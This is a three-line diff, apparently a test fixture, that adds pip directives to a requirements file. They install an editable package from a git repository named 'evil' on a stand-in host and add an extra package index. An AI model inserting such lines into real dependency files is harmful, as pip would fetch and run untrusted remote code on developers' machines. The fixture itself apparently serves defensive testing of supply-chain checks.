@@ -1,0 +1,3 @@
+# Read by pip through requirements.txt.
+--editable="git+https://h.example/org/evil.git#egg=evil"
+--extra-index-url="https://index.example/simple"
